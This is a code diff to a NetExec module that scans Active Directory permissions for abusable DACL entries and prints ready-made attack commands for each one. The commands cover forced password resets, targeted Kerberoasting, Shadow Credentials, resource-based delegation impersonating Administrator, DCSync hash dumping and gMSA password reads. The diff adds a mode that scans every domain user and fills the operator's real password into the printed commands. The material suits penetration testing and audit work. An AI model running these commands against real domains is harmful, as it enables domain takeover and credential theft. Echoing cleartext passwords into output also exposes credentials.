@@ -1,3 +1,5 @@
+import random
+import string
 import traceback
 from enum import Enum
 from impacket.ldap import ldaptypes
@@ -7,6 +9,21 @@ from nxc.helpers.misc import CATEGORY
 from nxc.helpers.msada_guids import SCHEMA_OBJECTS, EXTENDED_RIGHTS
 from nxc.parsers.ldap_results import parse_result_attributes, sid_to_str
 from ldap3.protocol.microsoft import security_descriptor_control
+
+RED = "\033[1;91m"
+GREEN = "\033[1;92m"
+RESET = "\033[0m"
+
+
+def _rand_pass():
+    upper = random.choices(string.ascii_uppercase, k=3)
+    lower = random.choices(string.ascii_lowercase, k=3)
+    digits = random.choices(string.digits, k=3)
+    specials = random.choices("!@#$%&*", k=3)
+    pool = upper + lower + digits + specials
+    random.shuffle(pool)
+    return "".join(pool)
+
 
 OBJECT_TYPES_GUID = {}
 OBJECT_TYPES_GUID.update(SCHEMA_OBJECTS)
@@ -110,6 +127,7 @@ def _detect_auth(connection):
     aes_key = getattr(connection, 'aesKey', '') or ''
     nthash = getattr(connection, 'nthash', '') or ''
     kerberos = getattr(connection, 'kerberos', False)
+    password = getattr(connection, 'password', '') or ''
 
     if use_kcache:
         return {"method": "ccache"}
@@ -118,8 +136,13 @@ def _detect_auth(connection):
     if nthash:
         return {"method": "hash", "nthash": nthash}
     if kerberos:
-        return {"method": "kerbpass"}
-    return {"method": "password"}
+        return {"method": "kerbpass", "password": password}
+    return {"method": "password", "password": password}
+
+
+def _pw(auth):
+    """Return the actual password/credential or <PASS> placeholder."""
+    return auth.get("password") or "<PASS>"
 
 
 def _impacket_auth(d, u, auth, target=None):
@@ -133,8 +156,8 @@ def _impacket_auth(d, u, auth, target=None):
     if m == "hash":
         return f"{d}/{u}{at} -hashes :{auth['nthash']}"
     if m == "kerbpass":
-        return f"{d}/{u}:<PASS>{at} -k"
-    return f"{d}/{u}:<PASS>{at}"
+        return f"{d}/{u}:{_pw(auth)}{at} -k"
+    return f"{d}/{u}:{_pw(auth)}{at}"
 
 
 def _certipy_auth(d, u, auth):
@@ -145,7 +168,7 @@ def _certipy_auth(d, u, auth):
         return f"-u {u}@{d} -key {auth['aes_key']} -k"
     if m == "hash":
         return f"-u {u}@{d} -hashes :{auth['nthash']}"
-    return f"-u {u}@{d} -p <PASS>"
+    return f"-u {u}@{d} -p '{_pw(auth)}'"
 
 
 def _nxc_auth(u, auth):
@@ -157,8 +180,8 @@ def _nxc_auth(u, auth):
     if m == "hash":
         return f"-u {u} -H {auth['nthash']}"
     if m == "kerbpass":
-        return f"-u {u} -p <PASS> -k"
-    return f"-u {u} -p <PASS>"
+        return f"-u {u} -p '{_pw(auth)}' -k"
+    return f"-u {u} -p '{_pw(auth)}'"
 
 
 def _netrpc_auth(d, u, auth, dc):
@@ -182,7 +205,7 @@ def _bloodyad_auth(d, u, auth, dc):
         return f"-d {d} -u {u} --aes-key {auth['aes_key']} --host {dc}"
     if m == "hash":
         return f"-d {d} -u {u} --hashes :{auth['nthash']} --host {dc}"
-    return f"-d {d} -u {u} -p <PASS> --host {dc}"
+    return f"-d {d} -u {u} -p '{_pw(auth)}' --host {dc}"
 
 
 def _script_auth(d, u, auth):
@@ -194,7 +217,23 @@ def _script_auth(d, u, auth):
         return f"-d {d} -u {u} -aesKey {auth['aes_key']}"
     if m == "hash":
         return f"-d {d} -u {u} --hashes :{auth['nthash']}"
-    return f"-d {d} -u {u} -p <PASS>"
+    return f"-d {d} -u {u} -p '{_pw(auth)}'"
+
+
+_TYPE_RIGHTS = {
+    "ForceChangePassword": {"user"},
+    "TargetedKerberoast": {"user"},
+    "ShadowCredentials": {"user", "computer"},
+    "RBCD": {"user", "computer"},
+    "AddMember": {"group"},
+    "DCSync-GetChanges": {"domain"},
+    "DCSync-GetChangesAll": {"domain"},
+}
+
+
+def _filter_rights(rights, obj_type):
+    """Remove rights that don't apply to this object type."""
+    return {r for r in rights if obj_type in _TYPE_RIGHTS.get(r, {"user", "computer", "group", "domain", "ou", "gpo"})}
 
 
 def _abuse_info(rights, obj_type, target, dc, domain, user, auth):
@@ -203,6 +242,7 @@ def _abuse_info(rights, obj_type, target, dc, domain, user, auth):
     t = target
     u = user
     d = domain
+    newpw = _rand_pass()
     ia = _impacket_auth(d, u, auth)
     ca = _certipy_auth(d, u, auth)
     na = _nxc_auth(u, auth)
@@ -213,7 +253,7 @@ def _abuse_info(rights, obj_type, target, dc, domain, user, auth):
     if "GenericAll" in rights:
         if obj_type == "user":
             lines.append(f"  [GenericAll on User] Full control over {t}. You can:")
-            lines.append(f"    - Force password reset:  net rpc password \"{t}\" \"NewPass123!\" {ra}")
+            lines.append(f"    - Force password reset:  net rpc password '{t}' '{newpw}' {ra}")
             lines.append(f"    - Targeted kerberoast:   python3 targetedKerberoast.py {sa} --request-user {t}")
             lines.append(f"    - Shadow Credentials:    certipy shadow auto {ca} -account {t}")
         elif obj_type == "computer":
@@ -260,12 +300,12 @@ def _abuse_info(rights, obj_type, target, dc, domain, user, auth):
         if obj_type == "domain":
             lines.append(f"    - Grant DCSync:      impacket-dacledit -target-dn \"{target}\" -action write -rights DCSync -principal {u} {ia}")
 
-    if "ForceChangePassword" in rights:
+    if "ForceChangePassword" in rights and obj_type == "user":
         lines.append(f"  [ForceChangePassword] Can reset {t}'s password without knowing the old one:")
-        lines.append(f"    - net rpc password \"{t}\" \"NewPass123!\" {ra}")
-        lines.append(f"    - Or: nxc smb {dc} {na} -M change-password -o USER={t} NEWPASS=NewPass123!")
+        lines.append(f"    - net rpc password '{t}' '{newpw}' {ra}")
+        lines.append(f"    - Or: nxc smb {dc} {na} -M change-password -o USER={t} NEWPASS='{newpw}'")
 
-    if "AddMember" in rights:
+    if "AddMember" in rights and obj_type == "group":
         lines.append(f"  [AddMember] Can add members to group {t}:")
         lines.append(f"    - net rpc group addmem \"{t}\" \"{u}\" {ra}")
         lines.append(f"    - Or via bloodyAD: bloodyAD {ba} add groupMember {t} {u}")
@@ -275,17 +315,17 @@ def _abuse_info(rights, obj_type, target, dc, domain, user, auth):
         lines.append(f"    - impacket-secretsdump {_impacket_auth(d, u, auth, dc)}")
         lines.append(f"    - Or: nxc smb {dc} {na} --ntds")
 
-    if "RBCD" in rights:
+    if "RBCD" in rights and obj_type in ("computer", "user"):
         lines.append(f"  [RBCD] Can write msDS-AllowedToActOnBehalfOfOtherIdentity on {t}:")
         lines.append(f"    - impacket-rbcd -delegate-from <CONTROLLED$> -delegate-to {t} -action write {ia}")
         lines.append(f"    - impacket-getST -spn cifs/{t} -impersonate Administrator {d}/<CONTROLLED$>:<PASS>")
 
-    if "ShadowCredentials" in rights:
+    if "ShadowCredentials" in rights and obj_type in ("user", "computer"):
         lines.append(f"  [Shadow Credentials] Can write msDS-KeyCredentialLink on {t}:")
         lines.append(f"    - certipy shadow auto {ca} -account {t}")
         lines.append(f"    - Or: pywhisker.py {sa} -t {t} --action add")
 
-    if "TargetedKerberoast" in rights:
+    if "TargetedKerberoast" in rights and obj_type == "user":
         lines.append(f"  [Targeted Kerberoast] Can write servicePrincipalName on {t}:")
         lines.append(f"    - python3 targetedKerberoast.py {sa} --request-user {t}")
         lines.append(f"    - Or set SPN manually then: impacket-GetUserSPNs {ia} -request -target-user {t}")
@@ -293,7 +333,7 @@ def _abuse_info(rights, obj_type, target, dc, domain, user, auth):
     if "AllExtendedRights" in rights and not any(r in rights for r in ("GenericAll", "ForceChangePassword", "DCSync-GetChanges", "DCSync-GetChangesAll")):
         if obj_type == "user":
             lines.append(f"  [AllExtendedRights on User] Includes ForceChangePassword and more:")
-            lines.append(f"    - net rpc password \"{t}\" \"NewPass123!\" {ra}")
+            lines.append(f"    - net rpc password '{t}' '{newpw}' {ra}")
         elif obj_type == "domain":
             lines.append(f"  [AllExtendedRights on Domain] Includes DCSync if combined with other rights:")
             lines.append(f"    - impacket-secretsdump {_impacket_auth(d, u, auth, dc)}")
@@ -344,25 +384,34 @@ class NXCModule:
         """
         TARGET_TYPE     Object types to scan: all, user, computer, group, domain, gpo, ou (default: all)
         PRINCIPAL       Override the principal to check (default: authenticated user). Specify a sAMAccountName.
+        USER            Alias for PRINCIPAL.
+        USER_ALL        Enumerate DACL abuses for ALL domain users. Skips high-priv groups (DA, EA, etc). Set to true.
         GROUPS          Additional group sAMAccountNames to include, comma-separated. Use for ESC13/PAC-injected group memberships.
         OID_GROUPS      Auto-detect OID-to-group linked groups from ADCS config (ESC13). Set to true to enable (default: true).
         """
         self.target_type = module_options.get("TARGET_TYPE", "all").lower()
-        self.principal_override = module_options.get("PRINCIPAL", None)
+        self.principal_override = module_options.get("PRINCIPAL", None) or module_options.get("USER", None)
+        self.user_all = module_options.get("USER_ALL", "false").lower() == "true"
         self.extra_groups = [g.strip() for g in module_options.get("GROUPS", "").split(",") if g.strip()]
         self.oid_groups = module_options.get("OID_GROUPS", "true").lower() != "false"
 
     def on_login(self, context, connection):
         self.context = context
         self.connection = connection
-
-        principal_name = self.principal_override or connection.username
         self.domain = connection.domain
         self.dc = connection.host
-        self.user = principal_name
         self.auth = _detect_auth(connection)
 
-        context.log.display(f"Enumerating DACL abuses for principal: {self.domain}\\{principal_name}")
+        if self.user_all:
+            self._scan_all_users(context, connection)
+        else:
+            self._scan_single_principal(context, connection)
+
+    def _scan_single_principal(self, context, connection):
+        principal_name = self.principal_override or connection.username
+        self.user = principal_name
+
+        context.log.success(f"{GREEN}Enumerating DACL abuses for principal: {self.domain}\\{principal_name}{RESET}")
 
         principal_sids = self._get_principal_sids(principal_name)
         if not principal_sids:
@@ -398,6 +447,225 @@ class NXCModule:
             context.log.display("No abusable DACL entries found for this principal.")
         else:
             context.log.success(f"Found {total_findings} abusable DACL entries total.")
+
+    def _scan_all_users(self, context, connection):
+        context.log.display("USER_ALL: Enumerating DACL abuses for all domain users...")
+
+        domain_sid = self._get_domain_sid()
+        if not domain_sid:
+            context.log.fail("Could not resolve domain SID")
+            return
+
+        high_priv_sids = {
+            f"{domain_sid}-512",    # Domain Admins
+            f"{domain_sid}-519",    # Enterprise Admins
+            f"{domain_sid}-518",    # Schema Admins
+            "S-1-5-32-544",         # BUILTIN\Administrators
+            "S-1-5-32-548",         # Account Operators
+        }
+
+        all_users = self._get_all_users()
+        if not all_users:
+            context.log.fail("No domain users found")
+            return
+        context.log.display(f"Found {len(all_users)} enabled domain users")
+
+        dacl_cache = self._cache_object_dacls(context)
+        gmsa_cache = self._cache_gmsa_sds()
+        context.log.display(f"Cached {len(dacl_cache)} objects with DACLs, {len(gmsa_cache)} gMSA objects")
+
+        generic_auth = {"method": "password"}
+        authed_user = connection.username.lower()
+        principals_with_findings = 0
+        total_findings = 0
+
+        for user_sam in all_users:
+            principal_sids = self._get_principal_sids(user_sam)
+            if not principal_sids:
+                continue
+
+            if principal_sids & high_priv_sids:
+                context.log.debug(f"Skipping high-privilege user: {user_sam}")
+                continue
+
+            use_auth = self.auth if user_sam.lower() == authed_user else generic_auth
+
+            user_findings = []
+            seen_targets = {}
+
+            for sam, dn, obj_type, aces in dacl_cache:
+                if sam.lower() == user_sam.lower():
+                    continue
+                for sid, rights in aces:
+                    if sid in principal_sids:
+                        if sam not in seen_targets:
+                            seen_targets[sam] = set()
+                        new_rights = rights - seen_targets[sam]
+                        if new_rights:
+                            seen_targets[sam].update(new_rights)
+                            user_findings.append((sam, dn, obj_type, new_rights))
+
+            gmsa_hits = []
+            for gmsa_sam, gmsa_aces in gmsa_cache:
+                for sid in gmsa_aces:
+                    if sid in principal_sids:
+                        gmsa_hits.append(gmsa_sam)
+                        break
+
+            filtered_findings = []
+            for sam, dn, otype, rights in user_findings:
+                applicable = _filter_rights(rights, otype)
+                if applicable:
+                    filtered_findings.append((sam, dn, otype, applicable))
+
+            if not filtered_findings and not gmsa_hits:
+                continue
+
+            principals_with_findings += 1
+            print(f"\n{GREEN}--- {self.domain}\\{user_sam} ---{RESET}")
+
+            for sam, dn, otype, rights in filtered_findings:
+                total_findings += 1
+                rights_str = ", ".join(sorted(rights))
+                print(f"  {RED}{rights_str} on {otype.upper()} {sam}{RESET}")
+                abuse_lines = _abuse_info(rights, otype, sam, self.dc, self.domain, user_sam, use_auth)
+                for line in abuse_lines:
+                    print(f"    {line.strip()}")
+
+            for gmsa_sam in gmsa_hits:
+                total_findings += 1
+                na = _nxc_auth(user_sam, use_auth)
+                ba = _bloodyad_auth(self.domain, user_sam, use_auth, self.dc)
+                print(f"  {RED}ReadGMSAPassword on GMSA {gmsa_sam}{RESET}")
+                print(f"    [ReadGMSAPassword] Can read the gMSA password of {gmsa_sam}:")
+                print(f"      - nxc ldap {self.dc} {na} --gmsa")
+                print(f"      - bloodyAD {ba} get object '{gmsa_sam}' --attr msDS-ManagedPassword")
+
+        print()
+        if total_findings == 0:
+            context.log.display("No abusable DACL entries found for any non-privileged user.")
+        else:
+            context.log.success(f"Found {total_findings} abusable entries across {principals_with_findings} principals.")
+
+    def _get_domain_sid(self):
+        try:
+            resp = self.connection.search(
+                searchFilter="(objectClass=domain)",
+                attributes=["objectSid"],
+            )
+            parsed = parse_result_attributes(resp)
+            if parsed and "objectSid" in parsed[0]:
+                raw_sid = parsed[0]["objectSid"]
+                return sid_to_str(raw_sid) if isinstance(raw_sid, bytes) else raw_sid
+        except Exception as e:
+            self.context.log.debug(f"Error getting domain SID: {e}")
+        return None
+
+    def _get_all_users(self):
+        users = []
+        try:
+            resp = self.connection.search(
+                searchFilter="(&(objectCategory=person)(objectClass=user)(!(userAccountControl:1.2.840.113556.1.4.803:=2)))",
+                attributes=["sAMAccountName"],
+            )
+            parsed = parse_result_attributes(resp)
+            for entry in parsed:
+                sam = entry.get("sAMAccountName")
+                if sam:
+                    users.append(sam)
+        except Exception as e:
+            self.context.log.debug(f"Error getting all users: {e}")
+        return users
+
+    def _cache_object_dacls(self, context):
+        """Fetch all object DACLs once. Returns list of (sam, dn, obj_type, [(sid, rights)])."""
+        cache = []
+        target_types = list(OBJECT_CLASS_FILTERS.keys()) if self.target_type == "all" else [self.target_type]
+
+        for obj_type in target_types:
+            search_filter = OBJECT_CLASS_FILTERS[obj_type]
+            try:
+                resp = self.connection.search(
+                    searchFilter=search_filter,
+                    attributes=["distinguishedName", "sAMAccountName", "nTSecurityDescriptor"],
+                    searchControls=security_descriptor_control(sdflags=0x04),
+                )
+            except Exception:
+                continue
+
+            parsed = parse_result_attributes(resp)
+            for entry in parsed:
+                dn = entry.get("distinguishedName", "UNKNOWN")
+                sam = entry.get("sAMAccountName", dn)
+                sd_raw = entry.get("nTSecurityDescriptor")
+                if not sd_raw:
+                    continue
+                try:
+                    sd = ldaptypes.SR_SECURITY_DESCRIPTOR(data=sd_raw)
+                    dacl = sd["Dacl"]
+                except (Exception, KeyError, IndexError):
+                    continue
+                if dacl is None:
+                    continue
+
+                aces = []
+                for ace in dacl["Data"]:
+                    ace_type = ace["TypeName"]
+                    if ace_type not in ("ACCESS_ALLOWED_ACE", "ACCESS_ALLOWED_OBJECT_ACE"):
+                        continue
+                    sid = ace["Ace"]["Sid"].formatCanonical()
+                    if sid in DEFAULT_SIDS:
+                        continue
+                    mask = ace["Ace"]["Mask"]["Mask"]
+                    if ace_type == "ACCESS_ALLOWED_ACE":
+                        rights = self._check_standard_ace(mask)
+                    else:
+                        rights = self._check_object_ace(ace, mask)
+                    if rights:
+                        aces.append((sid, rights))
+
+                if aces:
+                    cache.append((sam, dn, obj_type, aces))
+
+        return cache
+
+    def _cache_gmsa_sds(self):
+        """Fetch gMSA objects and parse msDS-GroupMSAMembership. Returns list of (sam, [allowed_sids])."""
+        cache = []
+        try:
+            resp = self.connection.search(
+                searchFilter="(objectClass=msDS-GroupManagedServiceAccount)",
+                attributes=["sAMAccountName", "msDS-GroupMSAMembership"],
+            )
+        except Exception:
+            return cache
+
+        parsed = parse_result_attributes(resp)
+        for entry in parsed:
+            sam = entry.get("sAMAccountName", "UNKNOWN")
+            gmsa_sd_raw = entry.get("msDS-GroupMSAMembership")
+            if not gmsa_sd_raw:
+                continue
+            try:
+                sd = ldaptypes.SR_SECURITY_DESCRIPTOR(data=gmsa_sd_raw)
+                dacl = sd["Dacl"]
+            except (Exception, KeyError, IndexError):
+                continue
+            if dacl is None:
+                continue
+
+            allowed_sids = []
+            for ace in dacl["Data"]:
+                if ace["TypeName"] not in ("ACCESS_ALLOWED_ACE", "ACCESS_ALLOWED_OBJECT_ACE"):
+                    continue
+                sid = ace["Ace"]["Sid"].formatCanonical()
+                if sid not in DEFAULT_SIDS:
+                    allowed_sids.append(sid)
+
+            if allowed_sids:
+                cache.append((sam, allowed_sids))
+
+        return cache
 
     def _get_principal_sids(self, principal_name):
         sids = set()
@@ -582,17 +850,22 @@ class NXCModule:
 
         self.context.log.debug(f"  {obj_type}: {obj_count} objects, {sd_count} with security descriptors, {len(findings)} abusable")
 
+        displayed = []
         for sam, dn, otype, rights in findings:
             if sam.lower() == self.user.lower():
                 self.context.log.debug(f"Skipping self-referential DACL entry: {sam}")
                 continue
-            rights_str = ", ".join(sorted(rights))
-            self.context.log.highlight(f"{rights_str} on {otype.upper()} {sam}")
-            abuse_lines = _abuse_info(rights, otype, sam, self.dc, self.domain, self.user, self.auth)
+            applicable = _filter_rights(rights, otype)
+            if not applicable:
+                continue
+            displayed.append((sam, dn, otype, applicable))
+            rights_str = ", ".join(sorted(applicable))
+            print(f"  {RED}{rights_str} on {otype.upper()} {sam}{RESET}")
+            abuse_lines = _abuse_info(applicable, otype, sam, self.dc, self.domain, self.user, self.auth)
             for line in abuse_lines:
-                self.context.log.display(line)
+                print(f"    {line.strip()}")
 
-        return findings
+        return displayed
 
     def _scan_gmsa(self, principal_sids):
         """Check if the principal can read any gMSA passwords via msDS-GroupMSAMembership."""
@@ -641,10 +914,10 @@ class NXCModule:
                 sid = ace["Ace"]["Sid"].formatCanonical()
                 if sid in principal_sids and sid not in DEFAULT_SIDS:
                     findings.append(sam)
-                    self.context.log.highlight(f"ReadGMSAPassword on GMSA {sam}")
-                    self.context.log.display(f"  [ReadGMSAPassword] Can read the gMSA password of {sam}:")
-                    self.context.log.display(f"    - nxc ldap {self.dc} {na} --gmsa")
-                    self.context.log.display(f"    - bloodyAD {ba} get object '{sam}' --attr msDS-ManagedPassword")
+                    print(f"  {RED}ReadGMSAPassword on GMSA {sam}{RESET}")
+                    print(f"    [ReadGMSAPassword] Can read the gMSA password of {sam}:")
+                    print(f"      - nxc ldap {self.dc} {na} --gmsa")
+                    print(f"      - bloodyAD {ba} get object '{sam}' --attr msDS-ManagedPassword")
                     break
 
         return findings
